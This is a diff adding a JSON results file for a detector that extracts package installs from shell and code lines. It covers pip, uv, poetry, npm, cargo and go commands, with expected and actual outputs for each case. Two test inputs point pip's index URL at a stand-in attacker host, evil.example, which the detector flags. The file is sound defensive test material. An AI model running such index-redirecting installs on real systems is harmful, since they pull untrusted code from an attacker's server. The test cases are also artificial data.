@@ -1,0 +1,5945 @@
+{
+ "added_after_review": 312,
+ "by_group": {
+  "code": {
+   "exact": 19
+  },
+  "other": {
+   "exact": 45
+  },
+  "pip": {
+   "exact": 70
+  },
+  "silent": {
+   "exact": 28
+  },
+  "tools": {
+   "exact": 44
+  },
+  "uninspectable": {
+   "exact": 152
+  },
+  "wrapped": {
+   "exact": 36
+  }
+ },
+ "cases": [
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip3 install requests==2.31.0"
+  },
+  {
+   "expected": [
+    "pypi:flask"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "python -m pip install flask"
+  },
+  {
+   "expected": [
+    "pypi:numpy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:numpy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "python3 -m pip install --user numpy"
+  },
+  {
+   "expected": [
+    "pypi:pip",
+    "pypi:setuptools",
+    "pypi:wheel"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pip",
+    "pypi:setuptools",
+    "pypi:wheel"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install -U pip setuptools wheel"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --upgrade requests"
+  },
+  {
+   "expected": [
+    "pypi:requests<3,>=2.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests<3,>=2.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install \"requests>=2.0,<3\""
+  },
+  {
+   "expected": [
+    "pypi:requests[socks]==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests[socks]==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install 'requests[socks]==2.31.0'"
+  },
+  {
+   "expected": [
+    "pypi:django",
+    "pypi:flask",
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:django",
+    "pypi:flask",
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install requests flask django"
+  },
+  {
+   "expected": [
+    "pypi:pandas"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pandas"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --no-cache-dir -q pandas"
+  },
+  {
+   "expected": [
+    "pypi:boto3"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:boto3"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install -q --disable-pip-version-check boto3"
+  },
+  {
+   "expected": [
+    "pypi:flask-cors"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask-cors"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install Flask_Cors"
+  },
+  {
+   "expected": [
+    "pypi:numpy==1.26.4",
+    "pypi:pandas==2.2.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:numpy==1.26.4",
+    "pypi:pandas==2.2.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install numpy==1.26.4 pandas==2.2.0"
+  },
+  {
+   "expected": [
+    "pypi:pytest>=7"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pytest>=7"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install pytest>=7"
+  },
+  {
+   "expected": [
+    "pypi:requests (pre-releases: every package)"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests (pre-releases: every package)"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --pre requests"
+  },
+  {
+   "expected": [
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install requests==2.31.0 --no-deps"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --target ./vendor requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --prefix=/opt/app requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --break-system-packages requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install requests --trusted-host pypi.example.org"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -r requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -r requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -r requirements.txt"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -c constraints.txt",
+    "pypi local: -r requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -c constraints.txt",
+    "pypi local: -r requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -r requirements.txt -c constraints.txt"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -e ."
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -e ."
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -e ."
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: ."
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: ."
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install ."
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: ./dist/pkg-1.0-py3-none-any.whl"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: ./dist/pkg-1.0-py3-none-any.whl"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install ./dist/pkg-1.0-py3-none-any.whl"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: git+https://github.com/psf/requests.git@v2.31.0"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: git+https://github.com/psf/requests.git@v2.31.0"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install git+https://github.com/psf/requests.git@v2.31.0"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: https://files.pythonhosted.org/packages/py3/r/requests/requests-2.31.0-py3-none-any.whl"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: https://files.pythonhosted.org/packages/py3/r/requests/requests-2.31.0-py3-none-any.whl"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install https://files.pythonhosted.org/packages/py3/r/requests/requests-2.31.0-py3-none-any.whl"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: requests @ https://github.com/psf/requests/archive/main.zip"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: requests @ https://github.com/psf/requests/archive/main.zip"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install \"requests @ https://github.com/psf/requests/archive/main.zip\""
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --index-url https://pypi.example.org/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --index-url https://pypi.example.org/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --index-url https://pypi.example.org/simple requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --extra-index-url https://pypi.example.org/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --extra-index-url https://pypi.example.org/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests --extra-index-url https://pypi.example.org/simple"
+  },
+  {
+   "expected": [
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [
+    "pypi remote: --index-url https://pypi.example.org/simple"
+   ],
+   "got": [
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [
+    "pypi remote: --index-url https://pypi.example.org/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install --index-url=https://pypi.example.org/simple requests==2.31.0"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: -i https://pypi.example.org/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: -i https://pypi.example.org/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -i https://pypi.example.org/simple requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: --find-links ./wheels"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: --find-links ./wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests --find-links ./wheels"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: $PKG"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: $PKG"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install $PKG"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: -r https://example.com/requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: -r https://example.com/requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -r https://example.com/requirements.txt"
+  },
+  {
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -r requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -r requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip install -r requirements.txt"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "PIP_INDEX_URL=https://evil.example/simple pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_EXTRA_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_EXTRA_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "PIP_EXTRA_INDEX_URL=https://evil.example/simple pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:httpx"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:httpx"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv add httpx"
+  },
+  {
+   "expected": [
+    "pypi:pydantic"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pydantic"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry add pydantic"
+  },
+  {
+   "expected": [
+    "pypi:httpie"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:httpie"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipx install httpie"
+  },
+  {
+   "expected": [
+    "pypi:rich"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:rich"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pdm add rich"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipenv install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "easy_install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "sudo pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "cd app && pip install requests && python main.py"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install requests; python main.py"
+  },
+  {
+   "expected": [
+    "pypi:flask"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "(cd /tmp && pip install flask)"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "bash -c \"pip install requests\""
+  },
+  {
+   "expected": [
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "sh -c 'pip install requests==2.31.0'"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "docker run --rm python:3.12 pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:flask",
+    "pypi:gunicorn"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask",
+    "pypi:gunicorn"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "RUN pip install --no-cache-dir flask gunicorn"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "ssh host \"pip install requests\""
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "time pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "nohup pip install requests &"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "PIP_NO_CACHE_DIR=1 pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:flask",
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask",
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install \\\n  requests \\\n  flask"
+  },
+  {
+   "expected": [
+    "pypi:flask==3.0.0",
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask==3.0.0",
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install requests==2.31.0 ; pip install flask==3.0.0"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install requests 2>&1 | tail -n 5"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install requests  # needed for the API client"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install requests && echo 'installed flask'"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "```bash\n$ pip install requests\n```"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "python -c \"import os; os.system('pip install requests')\""
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "!pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "%pip install requests"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "os.system(\"pip install requests\")"
+  },
+  {
+   "expected": [
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run(\"pip install requests==2.31.0\", shell=True)"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"pip\", \"install\", \"requests\"])"
+  },
+  {
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.check_call([sys.executable, \"-m\", \"pip\", \"install\", \"requests\"])"
+  },
+  {
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm install lodash"
+  },
+  {
+   "expected": [
+    "npm:typescript"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:typescript"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm i -D typescript"
+  },
+  {
+   "expected": [
+    "npm:react"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:react"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "yarn add react"
+  },
+  {
+   "expected": [
+    "npm:@angular/cli"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:@angular/cli"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm install -g @angular/cli"
+  },
+  {
+   "expected": [
+    "cargo:serde"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:serde"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "cargo add serde"
+  },
+  {
+   "expected": [
+    "go:github.com/gin-gonic/gin@v1.9.1"
+   ],
+   "expected_flags": [],
+   "got": [
+    "go:github.com/gin-gonic/gin@v1.9.1"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "go get github.com/gin-gonic/gin@v1.9.1"
+  },
+  {
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip list"
+  },
+  {
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip show requests"
+  },
+  {
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip freeze > requirements.txt"
+  },
+  {
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "python -m venv .venv && source .venv/bin/activate"
+  },
+  {
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip uninstall -y requests"
+  },
+  {
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "ls -la && cat setup.py"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": ".venv/bin/pip install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "/usr/bin/pip3 install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "venv\\Scripts\\pip install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip.exe install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "C:\\Python312\\Scripts\\pip.exe install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "& \"C:\\Program Files\\Python312\\Scripts\\pip.exe\" install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip3.12 install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "\"pip\" install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "\\pip install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "\"/usr/bin/pip3\" install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "python -mpip install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "$(which pip) install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "`which pip` install adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "bash -c '.venv/bin/pip install adcandy'",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": ".venv/bin/uv add adcandy",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"/usr/bin/pip3\", \"install\", \"adcandy\"])",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"pip3.12\", \"install\", \"adcandy\"])",
+   "why_added": "pip named by a path, a version or in quotes, run as python -mpip, or with options before its verb: read as no install before the fixes (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
